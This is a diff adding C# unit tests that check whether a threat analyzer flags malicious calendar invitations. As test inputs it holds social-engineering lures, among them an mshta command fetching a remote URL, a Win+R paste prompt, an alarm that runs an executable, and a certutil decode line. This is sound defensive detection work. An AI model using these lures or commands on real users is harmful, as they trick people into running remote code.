@@ -470,6 +470,18 @@ public sealed class EmailAnalysisTests
         Assert.Equal(!isAsked, result.Findings.Any(f => f.Contains("no request to run them was recognised", StringComparison.Ordinal)));
     }
 
+    /// <summary>Outlook shows an invitation like an email. What a program does with it is another matter.</summary>
+    [Theory]
+    [InlineData("DESCRIPTION:We talk about certutil and Mimikatz. Bring your questions.", ThreatVerdict.Benign)]
+    [InlineData("DESCRIPTION:Press Win+R and paste the text.", ThreatVerdict.Unknown)]
+    [InlineData("DESCRIPTION:Before the meeting\\, please run mshta https://files.garden-club.org/a", ThreatVerdict.Suspicious)]
+    [InlineData("X-ALT-DESC;FMTTYPE=text/html:<p>Press Win+R and paste the text.</p>", ThreatVerdict.Unknown)]
+    [InlineData("BEGIN:VALARM\r\nACTION:DISPLAY\r\nDESCRIPTION:Reminder\r\nTRIGGER:-PT15M\r\nEND:VALARM", ThreatVerdict.Benign)]
+    [InlineData("BEGIN:VALARM\r\nACTION:PROCEDURE\r\nATTACH:notepad.exe\r\nTRIGGER:-PT15M\r\nEND:VALARM", ThreatVerdict.Suspicious)]
+    [InlineData("ATTACH:certutil.exe -decode a b", ThreatVerdict.Suspicious)]
+    public void Invitation_IsReadLikeAnEmail(string lines, ThreatVerdict verdict) =>
+        Assert.Equal(verdict, new StaticArtifactAnalyzer(new IocExtractor()).Analyze("a.ics", Encoding.UTF8.GetBytes($"BEGIN:VCALENDAR\r\nBEGIN:VEVENT\r\nSUMMARY:Plan\r\n{lines}\r\nEND:VEVENT\r\nEND:VCALENDAR\r\n")).Verdict);
+
     /// <summary>The request can be in a picture, or in a language that is not known here. A command that is ready to use says enough.</summary>
     [Theory]
     [InlineData("\u6B21\u306E\u884C\u3092\u8CBC\u308A\u4ED8\u3051\u3066\u304F\u3060\u3055\u3044\u3002\r\nmshta https://files.garden-club.org/a", ThreatVerdict.Unknown)]
